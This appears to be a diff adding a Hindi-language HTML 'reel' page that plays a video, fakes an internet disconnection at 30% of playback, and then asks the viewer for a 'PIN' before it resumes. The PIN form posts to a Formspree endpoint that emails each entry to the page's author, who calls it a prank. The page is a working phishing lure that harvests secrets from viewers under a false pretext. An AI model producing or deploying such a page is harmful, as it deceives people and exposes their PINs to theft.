@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>रील देखो यार</title>
+    <style>
+        body { margin:0; padding:0; background:#000; overflow:hidden; font-family:Arial; color:white; }
+        video { width:100vw; height:100vh; object-fit:cover; }
+        #disconnectOverlay, #pinOverlay { display:none; position:fixed; inset:0; background:rgba(0,0,0,0.92); z-index:9999; flex-direction:column; justify-content:center; align-items:center; text-align:center; }
+        #disconnectOverlay h1 { font-size:3.2rem; margin:0 0 1.5rem; text-shadow:0 0 10px #ff0000; }
+        button { padding:14px 40px; font-size:1.4rem; font-weight:bold; border:none; border-radius:50px; cursor:pointer; transition:all 0.2s; }
+        #reconnect { background:#00ff9d; color:black; }
+        #reconnect:hover { background:#00cc7a; transform:scale(1.08); }
+        #pinOverlay input { padding:14px; font-size:1.5rem; width:220px; margin:1.2rem 0; text-align:center; border-radius:12px; border:2px solid #444; background:#111; color:white; }
+        #connect { background:#0066ff; color:white; }
+        #connect:hover { background:#0055cc; }
+    </style>
+</head>
+<body>
+
+    <video id="reel" muted playsinline>
+        <source src="mylife.mp4" type="video/mp4">
+    </video>
+
+    <div id="disconnectOverlay">
+        <h1>इंटरनेट डिसकनेक्टेड 😭</h1>
+        <button id="reconnect">Reconnect</button>
+    </div>
+
+    <div id="pinOverlay">
+        <h2>पिन डालो</h2>
+        <form id="pinForm" action="https://formspree.io/f/xxxxxxxx" method="POST">  <!-- अपना Formspree endpoint यहाँ डालो -->
+            <input type="text" id="pinCode" name="pin" placeholder="पिन यहाँ डालो" required>
+            <input type="hidden" name="_subject" value="नया पिन आया! Prank से">
+            <input type="hidden" name="_next" value="">  <!-- अगर चाहो तो थैंक यू पेज का URL डाल सकते हो -->
+            <button type="submit" id="connect">कनेक्ट करो</button>
+        </form>
+    </div>
+
+    <script>
+        const video = document.getElementById('reel');
+        const disconnect = document.getElementById('disconnectOverlay');
+        const pinOverlay = document.getElementById('pinOverlay');
+        const reconnectBtn = document.getElementById('reconnect');
+        const pinForm = document.getElementById('pinForm');
+        const pinInput = document.getElementById('pinCode');
+
+        let thirtyPercent = 999;
+        let alreadyConnected = false;
+
+        // अब URL में पिन चेक नहीं करेंगे, हर बार नॉर्मल शुरू होगा
+        video.addEventListener('loadedmetadata', () => {
+            thirtyPercent = video.duration * 0.3;
+        });
+
+        video.addEventListener('timeupdate', () => {
+            if (!alreadyConnected && video.currentTime >= thirtyPercent) {
+                video.pause();
+                disconnect.style.display = 'flex';
+            }
+        });
+
+        reconnectBtn.onclick = () => {
+            disconnect.style.display = 'none';
+            pinOverlay.style.display = 'flex';
+        };
+
+        // फॉर्म सबमिट होने पर वीडियो प्ले + लूप
+        pinForm.addEventListener('submit', (e) => {
+            const pin = pinInput.value.trim();
+            if (pin) {
+                // Formspree को सबमिट होने दो (ईमेल जाएगा)
+                alreadyConnected = true;
+                video.play().catch(() => {});
+                video.loop = true;
+                // पॉपअप हटा दो
+                pinOverlay.style.display = 'none';
+            } else {
+                e.preventDefault();
+                alert("पिन तो डाल भाई!");
+            }
+        });
+
+        // ऑटो प्ले ट्राई
+        video.play().catch(() => {});
+    </script>
+
+</body>
+</html>
